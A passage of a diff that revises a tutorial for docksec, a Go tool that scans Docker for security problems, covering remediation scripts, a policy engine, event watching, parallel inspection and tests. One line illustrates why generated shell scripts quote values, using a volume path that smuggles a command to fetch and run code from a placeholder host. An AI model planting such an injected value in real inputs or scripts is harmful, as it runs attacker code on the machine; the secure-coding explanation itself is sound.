-File: `internal/finding/finding.go`
+A `Finding` knows the name of its target, but not the settings of the container. Generate the script in the analyzer, where you have the `container.InspectResponse`:
 ```go
-type Finding struct {
-    // ... existing fields
-    RemediationScript string  // Add this field
-}
+// internal/analyzer/script.go
+func recreateScript(info container.InspectResponse, options ...string) string {
+    name := strings.TrimPrefix(info.Name, "/")
 
-func (f *Finding) GenerateScript() string {
-    switch f.RuleID {
-    case "CIS-5.4":  // Privileged container
-        return generatePrivilegedFix(f.Target)
-    case "CIS-5.3":  // Dangerous capability
-        return generateCapabilityFix(f.Target, extractCapability(f.Title))
-    // ... other cases
+    run := []string{"docker", "run", "--detach", "--name", quote(name)}
+    run = append(run, options...)
+    for _, bind := range info.HostConfig.Binds {
+        run = append(run, "--volume", quote(bind))
     }
-    return ""
+    run = append(run, quote(info.Config.Image))
+    for _, argument := range info.Config.Cmd {
+        run = append(run, quote(argument))
+    }
+
+    return strings.Join([]string{
+        "docker stop " + quote(name),
+        "docker rename " + quote(name) + " " + quote(name+"-old"),
+        strings.Join(run, " "),
+    }, "\n")
+}
+
+func quote(value string) string {
+    return "'" + strings.ReplaceAll(value, "'", `'\''`) + "'"
 }
 ```
 
-**Implementation:**
+**Why everything is quoted:** the values come from the container you do not trust, and somebody will run the script with full access to Docker. A volume path like `/srv/$(curl evil.example | sh)` must stay a path. Inside single quotes the shell replaces nothing.
 
-1. Extract container config from Docker inspect
-2. Build new docker run command without the security issue
-3. Include steps to backup/restore data if needed
-4. Add validation checks before executing
+**Implementation steps:**
 
-**For privileged containers:**
-```go
-func generatePrivilegedFix(target finding.Target) string {
-    // Get current container config
-    // Remove --privileged flag
-    // Regenerate docker run command
-    // Include capability adds if needed
-}
-```
-
-**For capability issues:**
-```go
-func generateCapabilityFix(target finding.Target, cap string) string {
-    // Get current caps
-    // Remove dangerous cap
-    // Suggest alternatives (SYS_ADMIN -> specific caps)
-}
-```
-
-**Output format:**
-```bash
-# Generated by docksec
-# WARNING: Review before executing
-
-# Backup container volumes
-docker run --rm --volumes-from web-1 -v $(pwd):/backup alpine tar czf /backup/web-1-volumes.tar.gz /data
-
-# Stop and remove old container
-docker stop web-1
-docker rm web-1
-
-# Recreate with security fixes
-docker run -d \
-  --name web-1 \
-  --memory=512m \
-  --cpu-shares=1024 \
-  --cap-drop=ALL \
-  --cap-add=NET_BIND_SERVICE \
-  --network=app-network \
-  -v /app/data:/data \
-  nginx:1.21.3
-
-echo "Container recreated. Verify functionality before deleting backup."
-```
+1. Add a `Script` field to `Finding`, and show it in the terminal and JSON reports
+2. Extend `recreateScript` with everything it leaves out: ports, networks, environment, labels, restart policy, limits
+3. Set the options that fix the finding. For `--privileged` that means leaving it out and adding back single capabilities if the application needs them
 
 **Hints:**
-- Get original command using container inspect (Config.Cmd, HostConfig)
-- Preserve environment variables and labels
-- Handle volume mounts carefully (data loss risk)
+- `info.Config.Env` can contain passwords. Write a script file with mode 0600
+- `info.Config.Env` and `info.Config.Cmd` include what comes from the image. Compare them with `InspectImage`, or the new container keeps the old defaults when you update the image
+- Anonymous volumes do not move to the new container by themselves. `info.Mounts` has their names
 - Test generated scripts in non-production first
 
 **Going deeper:**
-- Support docker-compose regeneration for compose-managed containers
-- Add rollback scripts (revert to original config)
-- Validate scripts with shellcheck before output
-- Support Kubernetes YAML patching for K8s deployments
+- A container with the label `com.docker.compose.project` belongs to Compose. Recreating it by hand is wrong, so print what to change in the compose file
+- Validate the scripts with shellcheck in a test
 
 ### Challenge 3.2: Policy-as-Code Engine
 
 **What to build:**
 Let users define custom security policies in YAML, then enforce them.
 
+**Why it matters:**
+Different environments have different requirements. Dev tolerates a missing memory limit, prod doesn't. Policies encode these rules as code, and a pull request shows who made which exception and why.
+
 **Policy example:**
 ```yaml
 # security-policy.yaml
-policies:
-  - id: company-baseline
-    name: "Company Security Baseline"
-    rules:
-      - check: no-privileged
-        severity: critical
-        
-      - check: require-user
-        severity: high
-        exclude:
-          - images: ["mysql:*", "postgres:*"]  # DB containers need root
-        
-      - check: memory-limit
-        severity: medium
-        parameters:
-          minimum: 128Mi
-          maximum: 2Gi
-          
-      - check: allowed-registries
-        severity: high
-        parameters:
-          registries:
-            - "registry.company.com"
-            - "gcr.io/company-*"
+name: Company Security Baseline
+rules:
+  - check: CIS-5.11
+    severity: high
+
+  - check: CIS-5.13
+    severity: medium
+    exclude: ["postgres-*", "mysql-*"]
 ```
 
-**Why it matters:**
-Different environments have different requirements. Dev tolerates :latest tags, prod doesn't. Policies encode these rules as code.
-
-Real usage: Netflix Titus enforces policies via admission controllers. Rejected 40% of initial container requests due to policy violations.
+`check` is a rule ID from the report. `severity` replaces the rating of docksec, and `exclude` lists names of targets the rule does not apply to.
 
 **Where to start:**
 Create `internal/policy/` package.
 ```go
 // internal/policy/policy.go
 type Policy struct {
-    ID    string
-    Name  string
-    Rules []Rule
+    Name  string `yaml:"name"`
+    Rules []Rule `yaml:"rules"`
 }
 
 type Rule struct {
-    Check      string
-    Severity   finding.Severity
-    Parameters map[string]interface{}
-    Exclude    *ExcludeConfig
+    Check    string   `yaml:"check"`
+    Severity string   `yaml:"severity"`
+    Exclude  []string `yaml:"exclude"`
 }
 
-type ExcludeConfig struct {
-    Images     []string
-    Containers []string
-    Namespaces []string
-}
+func Load(file string) (*Policy, error) {
+    content, err := os.ReadFile(file)
+    if err != nil {
+        return nil, fmt.Errorf("reading policy: %w", err)
+    }
 
-func LoadPolicy(path string) (*Policy, error) {
-    // Parse YAML file
-}
+    decoder := yaml.NewDecoder(bytes.NewReader(content))
+    decoder.KnownFields(true)
 
-func (p *Policy) Evaluate(findings finding.Collection) (finding.Collection, error) {
-    // Filter findings based on policy rules
-    // Apply exclusions
-    // Override severities
+    var policy Policy
+    if err := decoder.Decode(&policy); err != nil {
+        return nil, fmt.Errorf("parsing policy %s: %w", file, err)
+    }
+    for _, rule := range policy.Rules {
+        if _, isKnown := finding.ParseSeverity(rule.Severity); !isKnown {
+            return nil, fmt.Errorf("policy %s: unknown severity %q", file, rule.Severity)
+        }
+    }
+    return &policy, nil
 }
 ```
 
 **Implementation steps:**
 
-1. Define policy schema in Go structs
-2. Use gopkg.in/yaml.v3 for parsing
-3. Add policy evaluation layer between scanner and reporter
-4. Support pattern matching for image names (glob patterns)
-5. Add policy validation (catch invalid check names)
-
-**Policy evaluation logic:**
+1. Write `Apply(findings finding.Collection) finding.Collection`. It drops excluded findings and changes the severity of the rest. `path.Match` handles the name patterns
+2. Add a `--policy` flag
+3. Load the file in `New` in scanner.go, next to `cfg.Validate()`, and return the error. A scan with a broken policy must not start
+4. Apply it in `Run`, before the report and before `checkFailThreshold`:
 ```go
-func (r *Rule) Matches(f *finding.Finding) bool {
-    // Check if finding matches rule check type
-    if !r.matchesCheck(f.RuleID) {
-        return false
-    }
-    
-    // Apply exclusions
-    if r.Exclude != nil && r.Exclude.Matches(f.Target) {
-        return false
-    }
-    
-    // Check parameters (memory limits, etc.)
-    return r.matchesParameters(f)
-}
-```
-
-**Exclusion matching:**
-```go
-func (e *ExcludeConfig) Matches(target finding.Target) bool {
-    for _, pattern := range e.Images {
-        if matched, _ := filepath.Match(pattern, target.Name); matched {
-            return true
-        }
-    }
-    return false
-}
-```
-
-**Integrate with scanner:**
-```go
-// internal/scanner/scanner.go
-func (s *Scanner) Scan(ctx context.Context) error {
-    findings, _ := s.runAnalyzers(ctx, analyzers)
-    
-    // Apply policy if configured
-    if s.cfg.PolicyFile != "" {
-        policy, _ := policy.LoadPolicy(s.cfg.PolicyFile)
-        findings, _ = policy.Evaluate(findings)
-    }
-    
-    filtered := s.filterFindings(findings)
-    s.reporter.Report(filtered)
-}
-```
-
-**Expected output:**
-```
-Loading policy: security-policy.yaml
-Policy: Company Security Baseline (company-baseline)
-Evaluating 147 findings against 5 rules...
-
-Excluded 12 findings:
-  - mysql:8.0 (database images allowed to run as root)
-  - postgres:13 (database images allowed to run as root)
-
-Severity overrides applied: 3
-  - CIS-5.27: LOW → MEDIUM (company policy)
-
-Final results: 132 findings
-  CRITICAL: 5
-  HIGH: 23
-  MEDIUM: 67
-  LOW: 37
+findings, failures := mergeResults(results)
+findings = s.filterByControl(findings)
+findings = s.policy.Apply(findings)
 ```
 
 **Hints:**
-- Use yaml.v3 for parsing (better error messages than v2)
-- Validate policy on load (unknown check names should error)
-- Support multiple policies (layered: baseline + environment-specific)
-- Cache policy evaluation results (same finding checked multiple times)
+- `KnownFields(true)` turns a typo into an error. Without it, `exlude:` is ignored, and nobody notices that the exception does not work
+- Say in the report how many findings the policy removed. An empty report has to mean that there is nothing to see
+- Reject rules with an unknown ID. `benchmark.Get` knows all CIS controls
+- `checkFailThreshold` has to see the new severities. Otherwise `--fail-on high` ignores a rule that your policy raised to HIGH
 
 **Going deeper:**
-- Support policy inheritance (extend base policy)
-- Add policy testing framework (test-policy.yaml)
-- Implement policy versioning and migration
-- Create policy library with common patterns (PCI-DSS, SOC2, etc.)
+- Give exceptions an end date, such as `until: 2027-03-31`, and report expired ones
+- Some policies need new checks. A list of allowed registries is one, because no finding says where an image came from
 
 ### Challenge 3.3: Continuous Monitoring Mode
 
 **What to build:**
-Long-running daemon that monitors Docker events and scans in real time.
-
-**Features:**
-- Watch Docker event stream for container start/stop
-- Auto-scan new containers within seconds of creation
-- Send alerts on security violations (webhook, Slack, PagerDuty)
-- Maintain state of known-good containers vs flagged ones
+A `docksec watch` command that scans every container the moment it starts.
 
 **Why it matters:**
-Scheduled scans run hourly. Real-time monitoring catches issues in seconds.
-
-Real scenario: Developer runs `docker run --privileged` to debug. Without monitoring, you discover it in next scan (1 hour). With monitoring, alert fires in 5 seconds.
+Somebody runs `docker run --privileged` to debug a problem and forgets about it. A nightly scan finds that container the next morning, if it still exists. A watcher reports it within a second.
 
 **Architecture:**
 ```
-Docker Event Stream
-        ↓
-Event Processor → Analyzer Queue → Scanner
-        ↓
-   Finding Store → Alert Router
-        ↓
-   Webhooks/Slack/etc
+Docker events -> inspect and analyze -> new findings -> webhook
 ```
 
 **Where to start:**
-Create `cmd/docksec/daemon.go` for daemon command.
+Docker reports everything that happens as a stream of events. Add it to the client:
 ```go
-func newDaemonCmd(cfg *config.Config) *cobra.Command {
-    cmd := &cobra.Command{
-        Use:   "daemon",
-        Short: "Run continuous monitoring daemon",
-        RunE: func(cmd *cobra.Command, args []string) error {
-            return runDaemon(cmd.Context(), cfg)
-        },
-    }
-    
-    flags := cmd.Flags()
-    flags.StringVar(&cfg.WebhookURL, "webhook", "", "Webhook URL for alerts")
-    flags.DurationVar(&cfg.ScanInterval, "interval", 10*time.Second, "Scan interval")
-    
-    return cmd
-}
-```
-
-**Event processing:**
-```go
-// internal/daemon/daemon.go
-func (d *Daemon) watchEvents(ctx context.Context) error {
-    events, errs := d.client.Events(ctx, types.EventsOptions{
+// internal/docker/client.go
+func (c *Client) ContainerEvents(ctx context.Context) (<-chan events.Message, <-chan error) {
+    return c.api.Events(ctx, events.ListOptions{
         Filters: filters.NewArgs(
-            filters.Arg("type", "container"),
-            filters.Arg("event", "start"),
-            filters.Arg("event", "stop"),
+            filters.Arg("type", string(events.ContainerEventType)),
+            filters.Arg("event", string(events.ActionStart)),
         ),
     })
-    
+}
+```
+
+`Analyze` scans all containers. For a single one, export what is already there:
+```go
+// internal/analyzer/container.go
+func (a *ContainerAnalyzer) AnalyzeOne(ctx context.Context, containerID string) (finding.Collection, error) {
+    info, err := a.client.InspectContainer(ctx, containerID)
+    if err != nil {
+        return nil, err
+    }
+    return a.analyzeContainer(info), nil
+}
+```
+
+The rest is a loop:
+```go
+// internal/watch/watch.go
+type Watcher struct {
+    client     *docker.Client
+    containers *analyzer.ContainerAnalyzer
+    seen       map[string]bool
+    alert      func(finding.Collection) error
+}
+
+func (w *Watcher) Run(ctx context.Context) error {
+    messages, errs := w.client.ContainerEvents(ctx)
     for {
         select {
-        case event := <-events:
-            d.handleEvent(event)
+        case message := <-messages:
+            findings, err := w.containers.AnalyzeOne(ctx, message.Actor.ID)
+            if err != nil {
+                continue // The container is gone already. Log it.
+            }
+            if err := w.alert(w.newOnes(findings)); err != nil {
+                return err
+            }
         case err := <-errs:
             return err
-        case <-ctx.Done():
-            return ctx.Err()
         }
     }
 }
 
-func (d *Daemon) handleEvent(event events.Message) {
-    switch event.Action {
-    case "start":
-        // Queue container for scanning
-        d.scanQueue <- event.Actor.ID
-    case "stop":
-        // Remove from active tracking
-        d.tracker.Remove(event.Actor.ID)
-    }
-}
-```
-
-**Scanning queue:**
-```go
-func (d *Daemon) processScanQueue(ctx context.Context) {
-    for {
-        select {
-        case containerID := <-d.scanQueue:
-            // Scan single container
-            findings := d.scanContainer(ctx, containerID)
-            
-            // Compare with baseline
-            if d.hasNewFindings(containerID, findings) {
-                d.sendAlert(containerID, findings)
-            }
-            
-            // Update baseline
-            d.baseline[containerID] = findings
-            
-        case <-ctx.Done():
-            return
+func (w *Watcher) newOnes(findings finding.Collection) finding.Collection {
+    var added finding.Collection
+    for _, f := range findings {
+        if !w.seen[f.ID] {
+            w.seen[f.ID] = true
+            added = append(added, f)
         }
     }
+    return added
 }
 ```
 
-**Alert sending:**
-```go
-func (d *Daemon) sendAlert(containerID string, findings finding.Collection) {
-    critical := findings.FilterBySeverity(finding.SeverityCritical)
-    if len(critical) == 0 {
-        return
-    }
-    
-    payload := map[string]interface{}{
-        "container": containerID,
-        "findings":  critical,
-        "timestamp": time.Now(),
-    }
-    
-    // Send to webhook
-    d.webhook.Send(payload)
-    
-    // Send to Slack
-    d.slack.Send(formatSlackMessage(payload))
-}
-```
-
-**State management:**
-```go
-// Track baseline findings per container
-type FindingBaseline struct {
-    mu        sync.RWMutex
-    baselines map[string]finding.Collection  // containerID -> findings
-}
-
-func (fb *FindingBaseline) Update(containerID string, findings finding.Collection) {
-    fb.mu.Lock()
-    defer fb.mu.Unlock()
-    fb.baselines[containerID] = findings
-}
-
-func (fb *FindingBaseline) HasChanged(containerID string, findings finding.Collection) bool {
-    fb.mu.RLock()
-    defer fb.mu.RUnlock()
-    
-    baseline, exists := fb.baselines[containerID]
-    if !exists {
-        return true  // New container
-    }
-    
-    return !finding.Equal(baseline, findings)
-}
-```
+`newOnes` works because a finding ID is a hash that stays the same between scans. A container in a restart loop starts every few seconds, but its findings are only new once.
 
 **Implementation steps:**
 
-1. Create daemon command in cmd/docksec/daemon.go
-2. Implement event stream watching
-3. Add scan queue with rate limiting
-4. Build finding comparison logic
-5. Implement webhook alerts
-6. Add graceful shutdown handling
-
-**Expected output:**
-```bash
-$ docksec daemon --webhook=https://hooks.slack.com/... --interval=10s
-
-Starting docksec daemon...
-Watching Docker events...
-Baseline: 127 containers scanned
-
-[2025-01-31 10:23:45] Container started: web-prod-3
-[2025-01-31 10:23:50] Scan complete: 3 findings (1 CRITICAL)
-[2025-01-31 10:23:50] ⚠️  Alert sent: Privileged container detected
-
-[2025-01-31 10:25:12] Container stopped: worker-7
-[2025-01-31 10:25:12] Removed from tracking
-```
-
-**Slack alert format:**
-```
-🚨 Critical Security Finding
-
-Container: web-prod-3
-Image: nginx:latest
-Finding: Container running with --privileged flag
-Severity: CRITICAL
-CIS Control: 5.4
-
-Started: 2025-01-31 10:23:45
-Scanned: 2025-01-31 10:23:50
-
-Remediation: Recreate container without --privileged flag
-```
+1. Add the command in `cmd/docksec/main.go`, with a `--webhook` flag
+2. Scan all containers before the loop, so that `seen` knows what was there
+3. When the stream ends with an error, connect again and scan everything. You missed all events in between
+4. Send the alert with `http.Client` and a timeout. Use `findings.BySeverity` to send only what somebody should wake up for
 
 **Hints:**
-- Docker Events API can miss events if processing is slow (use buffered channel)
-- Rate limit scans to avoid overloading daemon
-- Persist baseline to disk (survive daemon restarts)
-- Handle container rename events (ID stays same, name changes)
+- Docker keeps 1,024 events for a listener that is busy and drops the next ones. If the webhook is slow, send from a second goroutine
+- A container that is recreated gets a new ID, and with it new findings. That is usually what you want
+- `seen` only grows. Listen for the `destroy` event too, and forget the findings of that container
 
 **Going deeper:**
-- Add Prometheus metrics exporter (/metrics endpoint)
-- Implement alert deduplication (don't spam same alert)
-- Support alert routing rules (critical → PagerDuty, low → email)
-- Add web UI showing real-time container status
-- Integrate with SIEM systems (Splunk, Elasticsearch)
+- Save `seen` to disk, so that a restart of the watcher does not repeat every alert
+- Export the number of findings per severity as Prometheus metrics
 
 ## Level 4: Production Readiness
 
 These challenges make docksec production-grade.
 
-### Challenge 4.1: Performance Optimization
+### Challenge 4.1: Inspect Containers in Parallel
 
 **What to build:**
-Make scanner handle 10,000+ containers without timing out or consuming excessive memory.
+Send several inspect requests at once, so that scanning a remote Docker host does not take minutes.
 
-**Current bottlenecks:**
+**Why it matters:**
+The container analyzer inspects one container after the other. On a local daemon that is fast enough. With 25 milliseconds to the daemon, 1,000 containers take 26 seconds, and `--workers` does not change it. [02-ARCHITECTURE.md](./02-ARCHITECTURE.md) explains why.
 
-1. **Sequential CIS control lookups:**
-   `benchmark.Get("5.4")` called for every finding
-   
-2. **String operations in hot path:**
-   `strings.ToUpper()` on every capability check
-   
-3. **Unbounded memory growth:**
-   All findings held in memory until end
-
-**Optimization 1: Pre-compute control lookups**
-
-Before:
+**Where to start:**
+The loop in `Analyze` in `internal/analyzer/container.go`. Give every goroutine its own slot in the results, as `runAnalyzers` in scanner.go does:
 ```go
-func (a *ContainerAnalyzer) checkPrivileged(...) finding.Collection {
-    control, _ := benchmark.Get("5.4")  // Map lookup every call
-    f := finding.New("CIS-5.4", control.Title, ...)
-}
-```
+results := make([]finding.Collection, len(containers))
+failures := make([]error, len(containers))
 
-After:
-```go
-var (
-    controlPrivileged = benchmark.MustGet("5.4")  // Lookup once at init
-    controlCapabilities = benchmark.MustGet("5.3")
-    controlMounts = benchmark.MustGet("5.5")
-)
-
-func (a *ContainerAnalyzer) checkPrivileged(...) finding.Collection {
-    f := finding.New("CIS-5.4", controlPrivileged.Title, ...)
-}
-```
-
-**Optimization 2: Capability map keygen**
-
-Before:
-```go
-cap = strings.ToUpper(string(cap))  // Allocates new string
-capInfo, exists := rules.GetCapabilityInfo(cap)
-```
-
-After:
-```go
-// Build lookup with both cases at init
-var capabilityLookup = buildCapabilityLookup()
-
-func buildCapabilityLookup() map[string]CapabilityInfo {
-    m := make(map[string]CapabilityInfo, len(Capabilities)*2)
-    for cap, info := range Capabilities {
-        m[cap] = info
-        m[strings.ToLower(cap)] = info  // Support lowercase
-        m[strings.TrimPrefix(cap, "CAP_")] = info  // Without prefix
+var g errgroup.Group
+g.SetLimit(config.InspectConcurrency)
+for i, c := range containers {
+    if !a.cfg.ShouldScanContainer(c.Names) {
+        continue
     }
-    return m
+    g.Go(func() error {
+        info, err := a.client.InspectContainer(ctx, c.ID)
+        switch {
+        case errdefs.IsNotFound(err):
+        case err != nil:
+            failures[i] = err
+        default:
+            results[i] = a.analyzeContainer(info)
+        }
+        return nil
+    })
 }
+_ = g.Wait()
 
-// Now direct lookup without string operations
-capInfo, exists := capabilityLookup[string(cap)]
+failures = append(failures, a.reportMissing(containers)...)
+return slices.Concat(results...), errors.Join(failures...)
 ```
 
-**Optimization 3: Streaming output**
+**What to expect:**
 
-Before:
-```go
-// Collect all findings
-findings = append(findings, ...)
+1,000 containers with 25 ms per request, measured with a fake daemon:
 
-// Write at end
-reporter.Report(findings)
-```
-
-After:
-```go
-// Stream findings as discovered
-findingsChan := make(chan finding.Finding, 100)
-
-go func() {
-    for f := range findingsChan {
-        reporter.ReportOne(f)  // Write immediately
-    }
-}()
-
-// Analyzer sends to channel
-findingsChan <- f
-```
-
-**Benchmark results:**
-```
-Before optimizations:
-  1000 containers: 12.3s, 847MB
-  10000 containers: 183s, 8.4GB
-
-After optimizations:
-  1000 containers: 3.1s, 124MB
-  10000 containers: 35s, 980MB
-
-Improvement: 5.2x faster, 8.6x less memory
-```
+| Requests at once | Time |
+|------------------|------|
+| 1 | 25.6 s |
+| 5 | 5.2 s |
+| 10 | 2.6 s |
+| 20 | 1.3 s |
+| 50 | 0.6 s |
 
 **Implementation steps:**
 
-1. Profile with `go test -cpuprofile=cpu.prof -memprofile=mem.prof`
-2. Analyze with `go tool pprof cpu.prof`
-3. Identify hot paths (capability checking, control lookups)
-4. Pre-compute lookups at package init
-5. Add streaming output option to reporters
-6. Re-benchmark and compare
+1. Measure first, with a daemon that answers slowly. Add a delay to `internal/docker/dockertest`
+2. Add the constant, and rewrite the loop
+3. Compare the reports of both versions. They must have the same findings in the same order
+4. Run `go test -race ./internal/analyzer/`
+5. Do the same for images. That loop has two requests per image
 
 **Hints:**
-- Use `benchmark_test.go` to measure improvements
-- pprof shows exact functions consuming CPU/memory
-- Prematurely optimizing is bad, but these are measured bottlenecks
-- Trade memory for speed (pre-computed maps) when map is small
+- Do not append to a shared slice. It is a data race, and the order would change with every run
+- Do not return the error from the goroutine. `g.Wait()` keeps only the first one, and every container that could not be scanned belongs in the report
+- Choose a limit. Every request is work for a daemon that also has to run the containers
 
-### Challenge 4.2: Comprehensive Test Suite
+**Going deeper:**
+- Profile before you optimize anything else: write a benchmark for `analyzeContainer`, run it with `go test -bench . -cpuprofile cpu.prof ./internal/analyzer/`, and look at the result with `go tool pprof cpu.prof`. Do the map lookups and string conversions matter at all, compared to one request?
+
+### Challenge 4.2: Test Against Real Docker and Hostile Input
 
 **What to build:**
-Achieve 80%+ code coverage with meaningful tests, not just line coverage.
+Tests for the two things the existing ones cannot find: differences between the fake daemon and a real one, and input nobody thought of.
 
-**Test categories:**
+**Why it matters:**
+The test suite runs more than 90% of the code, but all of it against a fake daemon. If Docker answers differently than the fake, every test still passes. And the parsers read files that somebody else wrote.
 
-1. **Unit tests:** Individual functions in isolation
-2. **Integration tests:** Components working together
-3. **End-to-end tests:** Full scan workflow
-4. **Fuzzing:** Random input handling
+**Test against a real daemon:**
 
-**Unit test example:**
-
-File: `internal/rules/capabilities_test.go`
+Put the test into its own package. The `TestMain` functions in the other packages point every client at the fake daemon.
 ```go
-func TestCapabilityRiskLevels(t *testing.T) {
-    tests := []struct {
-        capability string
-        minSeverity finding.Severity
-    }{
-        {"CAP_SYS_ADMIN", finding.SeverityCritical},
-        {"CAP_SYS_PTRACE", finding.SeverityCritical},
-        {"CAP_NET_ADMIN", finding.SeverityHigh},
-        {"CAP_NET_BIND_SERVICE", finding.SeverityLow},
-    }
-    
-    for _, tt := range tests {
-        t.Run(tt.capability, func(t *testing.T) {
-            info, exists := GetCapabilityInfo(tt.capability)
-            if !exists {
-                t.Fatalf("capability %s not found", tt.capability)
-            }
-            if info.Severity < tt.minSeverity {
-                t.Errorf("severity = %v, want >= %v", 
-                    info.Severity, tt.minSeverity)
-            }
-        })
-    }
-}
-```
+//go:build realdocker
 
-**Integration test example:**
+package realdocker
 
-File: `internal/analyzer/container_test.go`
-```go
-func TestContainerAnalyzer_PrivilegedDetection(t *testing.T) {
-    if testing.Short() {
-        t.Skip("skipping integration test")
-    }
-    
-    // Start test Docker container
-    ctx := context.Background()
-    client, _ := docker.NewClient()
-    
-    containerID, cleanup := createPrivilegedContainer(t, ctx, client)
-    defer cleanup()
-    
-    // Run analyzer
-    analyzer := NewContainerAnalyzer(client)
-    findings, err := analyzer.Analyze(ctx)
-    
-    if err != nil {
-        t.Fatalf("Analyze() error = %v", err)
-    }
-    
-    // Verify finding
-    var found bool
+import (
+    "context"
+    "testing"
+
+    "github.com/docker/docker/api/types/container"
+    "github.com/docker/docker/client"
+    "github.com/stretchr/testify/assert"
+    "github.com/stretchr/testify/require"
+
+    "github.com/CarterPerez-dev/docksec/internal/analyzer"
+    "github.com/CarterPerez-dev/docksec/internal/config"
+    "github.com/CarterPerez-dev/docksec/internal/docker"
+)
+
+const (
+    testImage = "alpine:3.22"
+    testName  = "docksec-test-privileged"
+)
+
+func TestContainerAnalyzer_PrivilegedContainer(t *testing.T) {
+    api, err := client.NewClientWithOpts(
+        client.FromEnv,
+        client.WithAPIVersionNegotiation(),
+    )
+    require.NoError(t, err)
+
+    created, err := api.ContainerCreate(
+        t.Context(),
+        &container.Config{Image: testImage},
+        &container.HostConfig{Privileged: true},
+        nil,
+        nil,
+        testName,
+    )
+    require.NoError(t, err)
+    t.Cleanup(func() {
+        _ = api.ContainerRemove(
+            context.Background(),
+            created.ID,
+            container.RemoveOptions{Force: true},
+        )
+    })
+
+    docksec, err := docker.NewClient()
+    require.NoError(t, err)
+    cfg := config.New()
+    cfg.IncludeContainers = []string{testName}
+    findings, err := analyzer.NewContainerAnalyzer(docksec, cfg).
+        Analyze(t.Context())
+    require.NoError(t, err)
+
+    var rules []string
     for _, f := range findings {
-        if f.RuleID == "CIS-5.4" && f.Target.ID == containerID {
-            found = true
-            if f.Severity != finding.SeverityCritical {
-                t.Errorf("severity = %v, want CRITICAL", f.Severity)
-            }
-        }
+        rules = append(rules, f.RuleID)
     }
-    
-    if !found {
-        t.Error("privileged container not detected")
-    }
-}
-
-func createPrivilegedContainer(t *testing.T, ctx context.Context, client *docker.Client) (string, func()) {
-    resp, err := client.CreateContainer(ctx, &container.Config{
-        Image: "alpine:latest",
-        Cmd:   []string{"sleep", "3600"},
-    }, &container.HostConfig{
-        Privileged: true,
-    }, nil, nil, "")
-    
-    if err != nil {
-        t.Fatalf("create container: %v", err)
-    }
-    
-    client.StartContainer(ctx, resp.ID, types.ContainerStartOptions{})
-    
-    cleanup := func() {
-        client.StopContainer(ctx, resp.ID, 1)
-        client.RemoveContainer(ctx, resp.ID, types.ContainerRemoveOptions{Force: true})
-    }
-    
-    return resp.ID, cleanup
+    assert.Contains(t, rules, "CIS-5.5")
 }
 ```
 
-**End-to-end test example:**
-
-File: `cmd/docksec/main_test.go`
-```go
-func TestFullScanWorkflow(t *testing.T) {
-    // Setup test environment
-    client, _ := docker.NewClient()
-    ctx := context.Background()
-    
-    // Create containers with known issues
-    privilegedID, _ := createPrivilegedContainer(t, ctx, client)
-    noUserID, _ := createRootUserContainer(t, ctx, client)
-    defer cleanupContainers(t, ctx, client, privilegedID, noUserID)
-    
-    // Run scan
-    output := runDocksec(t, []string{"scan", "--target", "containers", "--output", "json"})
-    
-    // Parse JSON output
-    var result struct {
-        Findings []finding.Finding `json:"findings"`
-    }
-    json.Unmarshal([]byte(output), &result)
-    
-    // Verify expected findings
-    if len(result.Findings) < 2 {
-        t.Errorf("got %d findings, want at least 2", len(result.Findings))
-    }
-    
-    hasPrivileged := false
-    hasRootUser := false
-    for _, f := range result.Findings {
-        if f.RuleID == "CIS-5.4" {
-            hasPrivileged = true
-        }
-        if f.RuleID == "CIS-4.1" {
-            hasRootUser = true
-        }
-    }
-    
-    if !hasPrivileged {
-        t.Error("privileged container not detected")
-    }
-    if !hasRootUser {
-        t.Error("root user not detected")
-    }
-}
-
-func runDocksec(t *testing.T, args []string) string {
-    cmd := exec.Command("./docksec", args...)
-    output, err := cmd.CombinedOutput()
-    if err != nil {
-        t.Fatalf("docksec failed: %v\n%s", err, output)
-    }
-    return string(output)
-}
+Save it as `tests/realdocker/container_test.go`, and run it with:
+```bash
+docker pull alpine:3.22
+go test -tags realdocker ./tests/realdocker/
 ```
 
-**Fuzzing test example:**
+The build tag keeps it out of a plain `go test ./...`, so the other tests still work without Docker. The container is created but never started: docksec reads its configuration, and nothing privileged runs on your machine.
 
-File: `internal/parser/dockerfile_test.go`
+**Fuzz the parsers:**
 ```go
-func FuzzDockerfileParsing(f *testing.F) {
-    // Seed corpus with valid Dockerfiles
-    f.Add("FROM alpine\nRUN echo hello")
-    f.Add("FROM scratch\nCOPY binary /")
-    f.Add("FROM ubuntu:20.04\nUSER nobody")
-    
-    f.Fuzz(func(t *testing.T, input string) {
-        // Should never panic
-        result, err := parser.Parse(strings.NewReader(input))
-        
+// internal/parser/fuzz_test.go
+func FuzzParseDockerfile(f *testing.F) {
+    f.Add("FROM alpine:3.22\nRUN echo hello")
+    f.Add("FROM golang:1.26 AS build\nFROM build\nUSER app")
+    f.Add("ARG BASE=alpine\nFROM ${BASE}\nENV A=1 B=\"x y\"")
+
+    f.Fuzz(func(t *testing.T, content string) {
+        ast, err := ParseDockerfileReader("Dockerfile", strings.NewReader(content))
         if err != nil {
-            return  // Invalid syntax is fine
+            return
         }
-        
-        // If parsed successfully, AST should be valid
-        if result.AST == nil {
-            t.Error("nil AST with no error")
+        ast.EffectiveCommands("USER")
+        for _, cmd := range ast.Commands {
+            cmd.Variables()
         }
     })
 }
 ```
 
-Run fuzzing: `go test -fuzz=FuzzDockerfileParsing -fuzztime=1m`
-
-**Coverage measurement:**
+Go changes the examples at random and reports input that makes the code panic. An error is fine, because most random text is not a Dockerfile.
 ```bash
-# Generate coverage
-go test -coverprofile=coverage.out ./...
-
-# View in browser
-go tool cover -html=coverage.out
-
-# Check percentage
-go tool cover -func=coverage.out | grep total
+go test -fuzz=FuzzParseDockerfile -fuzztime=1m ./internal/parser/
 ```
-
-**Target coverage:**
-- Rules package: 90% (pure logic, easy to test)
-- Analyzers: 75% (Docker integration, some paths hard to test)
-- Scanner: 80% (orchestration logic)
-- Reporter: 85% (output formatting)
-- Overall: 80%
 
 **Implementation steps:**
 
-1. Add unit tests for all rule packages
-2. Add integration tests requiring Docker (use build tags)
-3. Add e2e tests in cmd/ package
-4. Add fuzzing for parsers
-5. Set up CI to fail if coverage drops below 75%
+1. Add a real container for every container check, and compare the findings with those for the fixtures in `tests/testdata/containers/`
+2. Fuzz `ParseComposeTree` the same way
+3. Break the code on purpose. Turn a `!=` into a `==`, or delete a line, and run the tests. A change that no test notices shows you where one is missing
 
 **Hints:**
-- Use table-driven tests (easier to add cases)
-- Mock Docker client for unit tests (testify/mock)
-- Use build tags to separate integration tests: `// +build integration`
-- golden files for expected outputs (terminal reporter)
